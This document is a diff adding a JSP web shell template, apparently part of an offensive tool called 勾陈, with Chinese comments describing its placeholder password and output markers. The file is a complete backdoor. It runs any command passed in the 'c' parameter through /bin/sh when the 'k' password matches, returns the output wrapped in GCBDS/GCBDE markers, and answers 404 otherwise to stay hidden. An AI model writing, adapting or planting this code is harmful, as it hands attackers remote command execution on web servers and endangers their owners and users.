@@ -1,0 +1,28 @@
+<%--
+  勾陈语言包模板 jsp——最小执行桩（现场按需改写；占位符契约只认 {pass}）
+  协议：k=口令、c=命令文本（query 均可）；输出包裹 GCBDS…GCBDE
+  供 entry_exec out_prefix/out_suffix marker 切取。
+  注意：口令不含双引号（本桩 Java 字面量语境——引擎只闸单引号，jsp 桩
+  按需自行收紧或换字符比较形态）。
+--%>
+<%@ page import="java.io.*" %><%
+request.setCharacterEncoding("UTF-8");
+String gk = request.getParameter("k");
+String gc = request.getParameter("c");
+if (gk == null || !"{pass}".equals(gk) || gc == null || gc.isEmpty()) {
+    response.sendError(404);
+    return;
+}
+response.setContentType("text/plain; charset=utf-8");
+out.print("GCBDS");
+Process gp = Runtime.getRuntime().exec(new String[]{"/bin/sh", "-c", gc});
+BufferedReader gr = new BufferedReader(new InputStreamReader(gp.getInputStream(), "UTF-8"));
+StringBuilder gsb = new StringBuilder();
+String gl;
+while ((gl = gr.readLine()) != null && gsb.length() < 65536) {
+    gsb.append(gl).append('\n');
+}
+gr.close();
+out.print(gsb.toString());
+out.print("GCBDE");
+%>
